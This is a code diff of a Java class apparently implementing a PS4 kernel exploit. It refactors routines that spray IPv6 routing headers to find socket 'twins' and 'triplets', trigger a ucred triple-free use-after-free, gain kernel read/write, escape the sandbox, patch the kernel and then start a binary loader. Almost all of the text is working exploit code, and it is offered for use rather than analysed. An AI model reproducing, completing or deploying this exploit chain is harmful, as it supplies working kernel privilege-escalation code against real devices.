@@ -324,7 +324,6 @@ public class Poops {
         for (int i = 0; i < UIO_THREAD_NUM; i++) {
             read(uioSs0, leakBuffers[i], leakBuffers[i].size());
             if (leakBuffers[i].getLong(0x00) != 0x4141414141414141L) {
-                // triplets[1] = findTriplet(triplets[0], -1, UAF_TRIES);
                 triplets[1] = findTriplet(triplets[0], -1);
                 if (triplets[1] == -1) {
                     Status.println("kreadSlow triplet failure 1");
@@ -335,7 +334,6 @@ public class Poops {
         }
         uioState.waitForFinished();
         write(iovSs1, tmp, Int8.SIZE);
-        // triplets[2] = findTriplet(triplets[0], triplets[1], UAF_TRIES);
         triplets[2] = findTriplet(triplets[0], triplets[1]);
         if (triplets[2] == -1) {
             Status.println("kreadSlow triplet failure 2");
@@ -382,7 +380,6 @@ public class Poops {
         for (int i = 0; i < UIO_THREAD_NUM; i++) {
             write(uioSs1, buffer, buffer.size());
         }
-        // triplets[1] = findTriplet(triplets[0], -1, UAF_TRIES);
         triplets[1] = findTriplet(triplets[0], -1);
         if (triplets[1] == -1) {
             Status.println("kwriteSlow triplet failure 1");
@@ -390,7 +387,6 @@ public class Poops {
         }
         uioState.waitForFinished();
         write(iovSs1, tmp, Int8.SIZE);
-        // triplets[2] = findTriplet(triplets[0], triplets[1], UAF_TRIES);
         triplets[2] = findTriplet(triplets[0], triplets[1]);
         if (triplets[2] == -1) {
             Status.println("kwriteSlow triplet failure 2");
@@ -562,29 +558,6 @@ public class Poops {
         return -1;
     }
 
-    // // private static boolean findTwins(int timeout) {
-    // //     while (timeout-- != 0) {
-    // private static boolean findTwins() {
-    //     for (int tries = 0; tries < TWIN_TRIES; tries++) {
-    //         for (int i = 0; i < ipv6Socks.length; i++) {
-    //             sprayRthdr.putInt(0x04, RTHDR_TAG | i);
-    //             setRthdr(ipv6Socks[i], sprayRthdr, sprayRthdrLen);
-    //         }
-
-    //         for (int i = 0; i < ipv6Socks.length; i++) {
-    //             leakRthdrLen.set(Int64.SIZE);
-    //             getRthdr(ipv6Socks[i], leakRthdr, leakRthdrLen);
-    //             int val = leakRthdr.getInt(0x04);
-    //             int j = val & 0xFFFF;
-    //             if ((val & 0xFFFF0000) == RTHDR_TAG && i != j) {
-    //                 twins[0] = i;
-    //                 twins[1] = j;
-    //                 return true;
-    //             }
-    //         }
-    //     }
-    //     return false;
-    // }
     // Refactored findTwins
     private static boolean findTwins() {
         for (int tries = 0; tries < TWIN_TRIES; tries++) {
@@ -597,33 +570,6 @@ public class Poops {
         return false;
     }
 
-    // // private static int findTriplet(int master, int other, int timeout) {
-    // //     while (timeout-- != 0) {
-    // private static int findTriplet(int master, int other) {
-    //     for (int tries = 0; tries < UAF_TRIES; tries++) {
-    //         for (int i = 0; i < ipv6Socks.length; i++) {
-    //             if (i == master || i == other) {
-    //                 continue;
-    //             }
-    //             sprayRthdr.putInt(0x04, RTHDR_TAG | i);
-    //             setRthdr(ipv6Socks[i], sprayRthdr, sprayRthdrLen);
-    //         }
-
-    //         for (int i = 0; i < ipv6Socks.length; i++) {
-    //             if (i == master || i == other) {
-    //                 continue;
-    //             }
-    //             leakRthdrLen.set(Int64.SIZE);
-    //             getRthdr(ipv6Socks[master], leakRthdr, leakRthdrLen);
-    //             int val = leakRthdr.getInt(0x04);
-    //             int j = val & 0xFFFF;
-    //             if ((val & 0xFFFF0000) == RTHDR_TAG && j != master && j != other) {
-    //                 return j;
-    //             }
-    //         }
-    //     }
-    //     return -1;
-    // }
     // Refactored findTriplet
     private static int findTriplet(int master, int other) {
         for (int tries = 0; tries < UAF_TRIES; tries++) {
@@ -747,7 +693,6 @@ public class Poops {
             close(kq);
 
             // Find triplet.
-            //triplets[1] = findTriplet(triplets[0], triplets[2], UAF_TRIES);
             triplets[1] = findTriplet(triplets[0], triplets[2]);
             if (triplets[1] == -1) {
                 Status.println("kqueue triplets 1 failed ");
@@ -928,20 +873,14 @@ public class Poops {
                 Status.println("triggerUcredTripleFree: iov reclaim failed after max tries");
                 return false;
             }
-            // if (timeout <= 0) {
-            //     Status.println("iov reclaim failed");
-            //     return false;
-            // }
             triplets[0] = twins[0];
             close(dup(uafSock));
-            // triplets[1] = findTriplet(triplets[0], -1, UAF_TRIES);
             triplets[1] = findTriplet(triplets[0], -1);
             if (triplets[1] == -1) {
                 Status.println("triplets 1 failed");
                 return false;
             }
             write(iovSs1, tmp, Int8.SIZE);
-            // triplets[2] = findTriplet(triplets[0], triplets[1], UAF_TRIES);
             triplets[2] = findTriplet(triplets[0], triplets[1]);
             if (triplets[2] == -1) {
                 Status.println("triplets 2 failed");
@@ -1013,41 +952,37 @@ public class Poops {
 
         // perform setup
         Status.println("Pre-configuration");
-        if (!performSetup()) {
-            Status.println("pre-config failure");
-            cleanup();
-            return -3;
-        }
-        Status.println("Initial triple free");
-        if (!triggerUcredTripleFree()) {
-            Status.println("triple free failed");
-            cleanup();
-            return -4;
-        }
+        try {
+            if (!performSetup()) {
+                Status.println("pre-config failure");
+                return -3;
+            }
+            Status.println("Initial triple free");
+            if (!triggerUcredTripleFree()) {
+                Status.println("triple free failed");
+                return -4;
+            }
 
-        // do not print to the Status to increase stability here
-        // if (!achieveRw(KQUEUE_TRIES)) {
-        if (!achieveRw()) {
-            Status.println("Leak / RW failed");
-            cleanup();
-            return -6;
-        }
+            // do not print to the Status to increase stability here
+            if (!achieveRw()) {
+                Status.println("Leak / RW failed");
+                return -6;
+            }
 
-        Status.println("Escaping sandbox");
-        if (!escapeSandbox()) {
-            Status.println("Escape sandbox failed");
-            cleanup();
-            return -7;
-        }
+            Status.println("Escaping sandbox");
+            if (!escapeSandbox()) {
+                Status.println("Escape sandbox failed");
+                return -7;
+            }
 
-        Status.println("Patching system");
-        if (!applyKernelPatchesPS4()) {
-            Status.println("Applying patches failed");
+            Status.println("Patching system");
+            if (!applyKernelPatchesPS4()) {
+                Status.println("Applying patches failed");
+                return -8;
+            }
+        } finally {
             cleanup();
-            return -8;
         }
-
-        cleanup();
 
         BinLoader.start();
 
